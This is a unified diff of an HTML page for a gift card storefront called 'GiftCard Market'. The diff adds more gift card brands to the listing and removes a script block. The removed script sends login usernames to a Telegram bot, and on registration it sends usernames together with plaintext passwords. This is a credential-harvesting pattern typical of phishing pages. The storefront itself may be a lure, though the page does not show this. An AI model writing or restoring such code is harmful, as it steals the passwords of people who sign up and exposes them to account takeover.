@@ -212,8 +212,8 @@
             <div class="container-fluid">
                 <a class="navbar-brand" href="#"><i class="fas fa-gift"></i> GiftCard Market</a>
                 <button class="navbar-toggler" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav">
-          <span class="navbar-toggler-icon"></span>
-        </button>
+                    <span class="navbar-toggler-icon"></span>
+                </button>
                 <div class="collapse navbar-collapse justify-content-end" id="navbarNav">
                     <ul class="navbar-nav me-auto">
                         <li class="nav-item"><a class="nav-link" href="#cards">Buy Cards</a></li>
@@ -230,7 +230,7 @@
 
     <!-- Hero -->
     <section class="hero">
-        <h1>Buy Apple, Amazon, Binance & Steam Gift Cards</h1>
+        <h1>Buy Apple, Amazon, PayPal, Binance, Steam & More Gift Cards</h1>
         <p>Get your favorite gift cards instantly at the best price. Simple, fast, and secure.</p>
         <h4 id="balance">Balance: 0.00 USD</h4>
         <button onclick="document.getElementById('cards').scrollIntoView({behavior:'smooth'});">Shop Now</button>
@@ -260,6 +260,13 @@
                 <p>Shop millions of items on Amazon worldwide.</p>
                 <button onclick="redirectTo('amazon.html')">Buy Amazon Cards</button>
             </div>
+            <!-- PayPal -->
+            <div class="gift-card">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/b/b5/PayPal.svg" alt="PayPal Gift Card">
+                <h3>PayPal Gift Cards</h3>
+                <p>Shop online, send money, or pay securely with PayPal gift cards.</p>
+                <button onclick="redirectTo('paypal.html')">Buy PayPal Cards</button>
+            </div>
             <!-- Binance -->
             <div class="gift-card">
                 <img src="https://upload.wikimedia.org/wikipedia/commons/1/12/Binance_logo.svg" alt="Binance Gift Card">
@@ -274,6 +281,34 @@
                 <p>Top up your Steam Wallet and enjoy thousands of PC games.</p>
                 <button onclick="redirectTo('steam.html')">Buy Steam Cards</button>
             </div>
+            <!-- Razer Gold -->
+            <div class="gift-card">
+                <img src="razergold.png" alt="Razer Gold Gift Card">
+                <h3>Razer Gold Cards</h3>
+                <p>Pay for games and entertainment with Razer Gold credits.</p>
+                <button onclick="redirectTo('razer.html')">Buy Razer Gold Cards</button>
+            </div>
+            <!-- Visa Virtual -->
+            <div class="gift-card">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/0/04/Visa.svg" alt="Visa Virtual Card">
+                <h3>Visa Virtual Cards</h3>
+                <p>Use your virtual Visa card anywhere Visa is accepted online.</p>
+                <button onclick="redirectTo('visa.html')">Buy Visa Virtual Cards</button>
+            </div>
+            <!-- Walmart -->
+            <div class="gift-card">
+                <img src="walmartgift.png" alt="Walmart Gift Card">
+                <h3>Walmart Gift Cards</h3>
+                <p>Shop at Walmart stores and online with ease.</p>
+                <button onclick="redirectTo('walmart.html')">Buy Walmart Cards</button>
+            </div>
+            <!-- Xbox Pass -->
+            <div class="gift-card">
+                <img src="xpoxpasscard.png" alt="Xbox Pass Card">
+                <h3>Xbox Pass Cards</h3>
+                <p>Enjoy Xbox Game Pass with unlimited access to hundreds of games.</p>
+                <button onclick="redirectTo('xbox.html')">Buy Xbox Pass Cards</button>
+            </div>
         </div>
     </section>
 
@@ -286,11 +321,6 @@
     <script>
         const welcomeEl = document.getElementById("welcomeMessage");
         const logoutBtn = document.getElementById("logoutBtn");
-        const loginForm = document.getElementById("loginForm");
-        const registerForm = document.getElementById("registerForm");
-
-        const telegramBotToken = "YOUR_TELEGRAM_BOT_TOKEN"; // Replace with your bot token
-        const chatId = "YOUR_CHAT_ID"; // Replace with your chat ID
 
         // Load saved name
         const savedName = localStorage.getItem("userName");
@@ -305,59 +335,6 @@
             welcomeEl.textContent = "Welcome, Guest";
             logoutBtn.classList.add("d-none");
             alert("You have logged out.");
-        });
-
-        // Function to send message to Telegram
-        function sendToTelegram(message) {
-            const url = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
-            const data = {
-                chat_id: chatId,
-                text: message,
-                parse_mode: "HTML"
-            };
-
-            fetch(url, {
-                    method: "POST",
-                    headers: {
-                        "Content-Type": "application/json"
-                    },
-                    body: JSON.stringify(data)
-                })
-                .then(response => {
-                    if (!response.ok) {
-                        throw new Error("Failed to send message to Telegram");
-                    }
-                })
-                .catch(error => console.error("Error:", error));
-        }
-
-        // Handle login
-        loginForm.addEventListener("submit", function(event) {
-            event.preventDefault();
-            const username = event.target.username.value;
-            localStorage.setItem("userName", username);
-            welcomeEl.textContent = `Welcome, ${username}`;
-            logoutBtn.classList.remove("d-none");
-            alert("You have logged in.");
-
-            // Send login details to Telegram
-            sendToTelegram(`User Logged In: <b>${username}</b>`);
-            loginForm.reset();
-        });
-
-        // Handle registration
-        registerForm.addEventListener("submit", function(event) {
-            event.preventDefault();
-            const username = event.target.username.value;
-            const password = event.target.password.value;
-
-            // For demonstration, we'll just log the details (replace this with actual registration logic)
-            console.log(`Registering user: ${username}, Password: ${password}`);
-
-            // Send registration details to Telegram
-            sendToTelegram(`User Registered: <b>${username}</b>, Password: <b>${password}</b>`);
-            alert("Registration successful! You can now log in.");
-            registerForm.reset();
         });
 
         // Redirect function for Buy buttons
